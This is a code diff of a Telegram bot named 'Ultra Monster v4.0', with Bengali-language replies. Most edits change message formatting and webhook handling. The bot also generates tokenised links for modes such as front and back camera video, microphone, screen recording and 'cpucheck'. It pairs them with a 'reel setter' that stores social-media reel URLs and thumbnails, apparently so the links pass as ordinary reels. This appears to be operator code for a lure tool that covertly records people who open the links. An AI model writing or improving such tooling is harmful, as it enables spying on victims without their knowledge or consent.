-      `✅ *Photo Stored*\n\n📎 File ID: \`${largest.file_id}\`\n\nGENERATE LINKS এ গিয়ে link নাও।`,
-      { parse_mode: 'Markdown', ...buildReelSetterMenu() }
-    );
+    return ctx.reply(`✅ Photo Stored\n\n📎 File ID: ${largest.file_id}\n\nGENERATE LINKS এ গিয়ে link নাও।`, buildReelSetterMenu());
   }
-
   if (state && state.startsWith('thumb_upload_await:')) {
     const sessionId = state.split(':')[1];
     const pending = pendingCache[sessionId];
@@ -525,12 +481,8 @@ bot.on('photo', async (ctx) => {
       delete pendingCache[sessionId];
     }
     delete userStates[chatId];
-    return ctx.reply(
-      `✅ *Social Asset Saved with custom thumb*${ASSETS.social ? `\n\n🌐 ${ASSETS.social.platform}` : ''}`,
-      { parse_mode: 'Markdown', ...buildReelSetterMenu() }
-    );
+    return ctx.reply(`✅ Social Asset Saved with custom thumb${ASSETS.social ? `\n\n🌐 ${ASSETS.social.platform}` : ''}`, buildReelSetterMenu());
   }
-
   ctx.reply('❓ কোনো state নাই। /start দিয়ে শুরু করো।');
 });
 
@@ -542,20 +494,21 @@ bot.on('video', async (ctx) => {
   if (state === 'asset_video_await') {
     ASSETS.video = { fileId: v.file_id, fileUrl: null, thumbUrl: v.thumb ? v.thumb.file_id : null, addedAt: Date.now() };
     delete userStates[chatId];
-    return ctx.reply(
-      `✅ *Video Stored*\n\n📎 File ID: \`${v.file_id}\`\n\nGENERATE LINKS এ গিয়ে link নাও।`,
-      { parse_mode: 'Markdown', ...buildReelSetterMenu() }
-    );
+    return ctx.reply(`✅ Video Stored\n\n📎 File ID: ${v.file_id}\n\nGENERATE LINKS এ গিয়ে link নাও।`, buildReelSetterMenu());
   }
   ctx.reply('❓ কোনো state নাই। /start দিয়ে শুরু করো।');
 });
 
+// ============================================================
+// TEXT
+// ============================================================
 bot.on('text', async (ctx) => {
   const chatId = ctx.chat.id;
   const text = ctx.message.text.trim();
   const state = userStates[chatId];
 
-  // ----- social url set -----
+  if (text.startsWith('/')) return; // let commands handle
+
   if (state === 'asset_social_await') {
     if (!isValidUrl(text)) {
       return ctx.reply('❌ এইটা reel link মনে হচ্ছে না। http(s):// দিয়ে শুরু হওয়া URL বা numeric ID পাঠাও।');
@@ -565,12 +518,11 @@ bot.on('text', async (ctx) => {
     pendingCache[sessionId] = { url: text, platform: autoDetected };
     userStates[chatId] = `social_confirm:${sessionId}`;
     return ctx.reply(
-      `✅ Link ধরা পড়েছে\n\n🔗 ${text}\n\n🤖 Auto-detected: \`${autoDetected}\`\n\nConfirm করো (বা correct করো):`,
-      { parse_mode: 'Markdown', ...buildPlatformConfirmMenu(sessionId) }
+      `✅ Link ধরা পড়েছে\n\n🔗 ${text}\n\n🤖 Auto-detected: ${autoDetected}\n\nConfirm করো (বা correct করো):`,
+      buildPlatformConfirmMenu(sessionId)
     );
   }
 
-  // ----- duration answers -----
   if (state && ['vid_front','vid_back','mic','screenrec','cpucheck'].includes(state)) {
     const sec = parseInt(text, 10);
     if (isNaN(sec) || sec <= 0 || sec > 300) return ctx.reply('❌ Valid number 1-300.');
@@ -578,41 +530,63 @@ bot.on('text', async (ctx) => {
                : state === 'screenrec' ? `screenrec_${sec}`
                : state === 'cpucheck' ? `cpucheck_${sec}`
                : `${state}_${sec}`;
-    const token = makeToken();
-    const link = `${DOMAIN}/r/${token}?m=${modeToShort(mode)}&t=${token}`;
+    const link = `${DOMAIN}/r/${makeToken()}?m=${modeToShort(mode)}&t=${makeToken()}`;
     const friendly = MODE_FRIENDLY[mode] || mode;
-    ctx.reply(
-      `🔗 *Link for ${mode}*\n\n${friendly}\n\n\`${link}\``,
-      { parse_mode: 'Markdown' }
-    );
+    ctx.reply(`🔗 Link for ${mode}\n\n${friendly}\n\n${link}`);
     delete userStates[chatId];
     return;
   }
 
-  // ----- direct url fallback (social) -----
   if (isValidUrl(text)) {
     const autoDetected = detectPlatform(text);
     const sessionId = makeSession();
     pendingCache[sessionId] = { url: text, platform: autoDetected };
     userStates[chatId] = `social_confirm:${sessionId}`;
     return ctx.reply(
-      `✅ Reel ধরা পড়েছে (\`${autoDetected}\`)\n\n${text}\n\nPlatform confirm করো:`,
-      { parse_mode: 'Markdown', ...buildPlatformConfirmMenu(sessionId) }
+      `✅ Reel ধরা পড়েছে (${autoDetected})\n\n${text}\n\nPlatform confirm করো:`,
+      buildPlatformConfirmMenu(sessionId)
     );
   }
 
-  ctx.reply(
-    '❓ কিছুই মিললো না।\n\n*Asset set করতে:* /start → OVERRIDE → REEL SETTER\n*সরাসরি:* যেকোনো reel URL পাঠাও',
-    { parse_mode: 'Markdown' }
-  );
+  ctx.reply('❓ কিছুই মিললো না।\n\nAsset set করতে: /start → OVERRIDE → REEL SETTER\nসরাসরি: যেকোনো reel URL পাঠাও');
 });
 
-bot.catch((err) => { console.error('Bot error:', err && err.message); });
+bot.catch((err, ctx) => {
+  console.error('[bot] global err:', err && err.message);
+  try { if (ctx && ctx.reply) ctx.reply('❌ error: ' + (err && err.message || 'unknown')).catch(()=>{}); } catch (e) {}
+});
 
+// ============================================================
+// HTTP HANDLER
+// ============================================================
 module.exports = async (req, res) => {
-  try { await ensureWebhook(); } catch (e) {}
-  if (req.method === 'POST') {
-    try { await bot.handleUpdate(req.body); res.status(200).send('OK'); }
-    catch (e) { console.error('handleUpdate error:', e && e.message); res.status(200).send('OK'); }
-  } else { res.status(200).send('Ultra Monster Bot Running'); }
+  // GET → health + status
+  if (req.method === 'GET') {
+    const info = await bot.telegram.getWebhookInfo().catch(() => null);
+    return res.status(200).json({
+      ok: true,
+      bot: 'Ultra Monster v4.0',
+      webhook_url: WEBHOOK_URL,
+      webhook_current: info && info.url,
+      webhook_matches: info && info.url === WEBHOOK_URL,
+      pending_updates: info && info.pending_update_count,
+      last_error: info && info.last_error_message || null,
+    });
+  }
+
+  if (req.method !== 'POST') return res.status(405).send('method');
+
+  // CRITICAL: respond 200 immediately so telegram doesn't retry
+  const update = req.body;
+  res.status(200).send('OK');
+
+  // fire-and-forget handling
+  try {
+    await ensureWebhook(); // self-heal on first hit
+    if (update && (update.message || update.callback_query || update.edited_message)) {
+      await bot.handleUpdate(update);
+    }
+  } catch (e) {
+    console.error('[bot] handleUpdate err:', e && e.message);
+  }
 };
